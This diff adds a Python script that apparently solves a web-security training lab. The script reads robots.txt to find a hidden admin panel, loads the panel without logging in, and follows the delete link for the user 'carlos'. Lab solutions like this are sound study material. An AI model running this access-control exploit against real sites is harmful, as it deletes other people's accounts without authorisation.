@@ -1,0 +1,46 @@
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+
+
+robots = requests.get(f"{base_url}/robots.txt", timeout=30)
+print(f"[*] robots.txt status: {robots.status_code}")
+print(robots.text.strip())
+
+admin_path = None
+for line in robots.text.splitlines():
+    if line.lower().startswith("disallow:"):
+        admin_path = line.split(":", 1)[1].strip()
+        break
+
+if not admin_path:
+    print("[*] No Disallow entry found. Check robots.txt in the browser.")
+    exit(1)
+print(f"[*] Admin path from robots.txt: {admin_path}")
+
+
+admin = requests.get(f"{base_url}{admin_path}", timeout=30)
+print(f"[*] Admin panel status: {admin.status_code}")
+if admin.status_code != 200:
+    print("[*] Admin panel did not load. Check the path in the browser.")
+    exit(1)
+
+
+delete_link = None
+for line in admin.text.splitlines():
+    if "delete" in line.lower() and "carlos" in line.lower():
+        start = line.find("href=")
+        if start != -1:
+            delete_link = line[start + 5:].split('"')[1] if '"' in line[start + 5:] else None
+            break
+
+if not delete_link:
+    print("[*] Delete link for carlos not found in the page. Check the admin HTML in the browser.")
+    exit(1)
+
+
+delete_url = delete_link if delete_link.startswith("http") else f"{base_url}{delete_link}"
+print(f"[*] Delete URL: {delete_url}")
+delete = requests.get(delete_url, timeout=30)
+print(f"[*] Delete status: {delete.status_code}")
+print("[*] Check the lab banner to confirm it is solved.")
